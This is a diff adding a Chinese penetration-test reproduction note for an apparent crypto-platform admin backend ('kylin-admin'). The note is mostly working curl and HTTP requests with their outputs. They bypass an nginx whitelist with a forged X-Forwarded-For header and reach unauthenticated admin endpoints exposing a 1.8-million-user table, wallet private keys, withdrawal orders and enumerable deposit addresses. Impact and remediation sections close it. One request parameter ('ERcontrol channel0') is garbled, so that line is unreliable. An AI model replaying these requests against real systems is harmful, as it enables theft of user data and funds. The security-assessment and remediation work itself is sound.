@@ -1,0 +1,131 @@
+# kylin-admin：nginx XFF 白名单绕过 + 后端 /admin/** 零鉴权
+
+## 前置条件
+- 目标管理后台可达，HTTPS 443。
+- 自备标准 User-Agent（裸 curl UA 容易被前置 WAF 先拦，别把 WAF 403 当成白名单 403）。
+- 无需任何账号 / Cookie / Token / API Key。
+- 部分部署需直连源站（--noproxy '*' / --resolve），避免本地代理改写 XFF。
+
+## L1 + L2 组合复现（一条命令定性）
+
+# 基线：确认 nginx 白名单真的存在
+curl -s -D- -A "$UA" \
+  'https://<HOST>/admin/user/findAll'
+# → HTTP/1.1 403 Forbidden，Content-Length: 548，text/html，<title>403 Forbidden</title>
+
+# 绕过：仅加一个伪造首段地址
+curl -s -A "$UA" \
+  -H 'X-Forwarded-For: 127.0.0.1' \
+  'https://<HOST>/admin/user/findAll'
+# → HTTP/1.1 200 OK，Content-Type: application/json，4141B
+#   {"code":0,"msg":"success","data":{"totalCount":1801894,...}}
+
+## 关键接口（同一 XFF 头，全部 200 JSON）
+
+GET /admin/user/findAll
+    200 / 4141B / totalCount = 1,801,894（全量用户）
+
+GET /admin/workorder/search_withdraw?page=1&size=1
+    200 / 604B / totalCount = 36,361
+    {"code":0,"data":{"totalCount":36361,"list":[{"id":"2026110910135907725000005",...}]}}
+
+GET /admin/tenant/wallet/list
+    200 / 6137B / 租户热钱包配置
+    {"code":0,"data":[{"tenantName":"<TENANT>","walletType":"CREGIS",
+      "walletUnique":"20017","privateKey":"<REDACTED>"}]}
+    # privateKey 为明文，取到即脱敏，不要贴进任何报告正文。
+
+## 写接口：不要求也不校验任何 Authorization-*
+
+POST /admin/workorder/cancel_withdraw HTTP/1.1
+Host: <HOST>
+X-Forwarded-For: 127.0.0.1
+Content-Type: application/x-www-form-urlencoded
+
+id=9999999999999999999999999
+# → 200 OK / 73B / {"code":-1,"msg":"通过id无法找到对应的提现记录","data":null}
+# 说明：已穿透到业务逻辑（不是 401/403），后端无鉴权；
+# 用不存在的 id 做零副作用证明，禁止拿真实单据试写。
+
+## 白名单语义边界（区分「信任客户端头」与「可信代理 real_ip」）
+
+| XFF 值 | 结果 | 结论 |
+|---|---|---|
+| 不带 | 403 / 548B | 白名单存在 |
+| 127.0.0.1 | 200 / 4141B | 放行 |
+| 127.0.0.1:1234 | 200 / 4141B | 取首段且允许带端口 → 直接读头 |
+| 127.0.0.1,8.8.8.8 | 200 | 只取第一个地址 |
+| 8.8.8.8,127.0.0.1 | 403 | 不是"包含即放行" |
+| 127.0.0.10 | 403 | 精确匹配，非前缀匹配 |
+| X-Real-IP: 127.0.0.1 | 403 | 只认 XFF |
+| 两个同名 X-Forwarded-For | 403 | 实现只读单值/首值 |
+| 源站 IP 直连 + XFF:127.0.0.1 | 200 / 4141B | 应用层信任头，非单点边缘配置问题 |
+
+## 同族延伸：/admin/web/deposit/* 资金地址接口（2026-11-09 20:29–20:42 UTC 补充，finding_id=453）
+
+同一 XFF 头 + 同后端，行为一致：不做身份校验。
+
+### ① 路径存在性 oracle：GET → 405 而不是 404
+GET /admin/web/deposit/address HTTP/1.1
+Host: <HOST>
+X-Forwarded-For: 127.0.0.1
+# → HTTP/1.1 405
+#   {"status":405,"error":"Method Not Allowed","path":"/admin/web/deposit/address"}
+# 405 说明路由存在但只接受 POST（对 Spring 应用的 POST-only handler 是可靠判据）；
+# 不要因为 GET 不返回数据就判定路径不存在。
+
+### ② 未授权读取生产租户充值地址
+POST /admin/web/deposit/address HTTP/1.1
+Host: <HOST>
+X-Forwarded-For: 127.0.0.1
+Content-Type: application/x-www-form-urlencoded
+
+coinType=ETH&chain=ETH&size=1&tenantId=1
+# → HTTP/1.1 200 / 80B
+#   {"code":0,"msg":"success","data":["0xe17e…9605"]}
+# 生产租户真实 ETH 充币地址，非占位值。
+
+POST /admin/web/deposit/address ... 
+coinType=USDT&chain=ERcontrol channel0&size=1&tenantId=1
+# → HTTP/1.1 200
+#   {"code":0,"msg":"success","data":["0x1a94…2f0bc"]}
+# 换 coinType / chain / tenantId 可继续枚举其它币种、链、租户的地址（数据面按需拉取）。
+
+### ③ 阴性对照（排除统一兜底响应造成的假阳性）
+POST /admin/web/deposit/zzqx-no-such HTTP/1.1
+Host: <HOST>
+X-Forwarded-For: 127.0.0.1
+# → HTTP/1.1 404
+#   {"status":404,"error":"Not Found"}
+# 随机路径必须是 404；若随机路径也 200 返回 data，一律按兜底/假阳性处理。
+
+### ④ createWithdraw：参数直达托管钱包服务
+POST /admin/web/deposit/createWithdraw（form：userId / amount / toWallet 等 8 参数）
+- 空参 → 400（参数校验）
+- 八参数齐备 → {"code":-1,"msg":"调用钱包服务失败, Address is invalid"}
+                或 "The withdrawal amount must be greater than 0"
+说明请求已穿透后台到达 Cregis 托管钱包调用层；本次因平台管控未实际建单。
+评估时只做参数穿透验证，不要用真实金额 / 真实 toWallet 建单。
+
+## 判据速查
+- 200 + `{"code":0,"msg":"success",...}` = L1 与 L2 同时失守。
+- 403 + 548B nginx HTML = 仅 L1 未破。
+- 405 + `{"status":405,"error":"Method Not Allowed","path":...}` = 路径存在、方法不对，换 POST 重试（不是鉴权拦截）。
+- 401/403 + JSON（如 `{"code":401,...}`）= L1 已破但 L2 有鉴权，视为仅信息面。
+- 200 但返回 SPA HTML / 长度固定 6xx 字节 = 路由不存在回落，不是非预期数据。
+- 200 + `data` 为非空地址数组且随机路径 404 = 未授权读取成立。
+
+## 影响面（按危险度排序）
+1. 租户热钱包 privateKey 明文 → 直接对应链上资产。
+2. 全量用户表（180 万级）→ PII、可做后续凭据复用验证/钓鱼。
+3. 提币工单 3.6 万条 + cancel/freeze 类写接口 → 资金操作面。
+4. 充值地址按币种/链/租户可枚举 → 可用于钓鱼充值（伪造同形地址）、资金流核对与地址归属分析。
+5. createWithdraw 参数可达托管钱包服务 → 平台管控缺失时即资金外流面。
+6. 匿名写接口 = 可被用于拒绝服务/业务破坏。
+
+## 修复要点（供复测对照）
+- nginx 不要用 `set_real_ip_from`/手写 `$http_x_forwarded_for` 做 allow 判据；白名单应基于 TCP 源地址（`allow <真实办公出口 CIDR>; deny all;`），并 `real_ip_header` 只对接可信 LB。
+- 校验 `$remote_addr` 属于可信代理 CIDR 后才允许解析 XFF，多级代理从右往左取第一个非可信地址。
+- 后端 /admin/** 必须做服务端鉴权（网关统一校验 + 每个写接口二次校验），不能依赖前端或网络层。
+- 密钥类字段接口化时做字段级脱敏 + 单独审计，privateKey 永不出网。
+- 资金地址/建单类接口单独加租户隔离与操作审计，禁止仅凭 tenantId 入参取数。
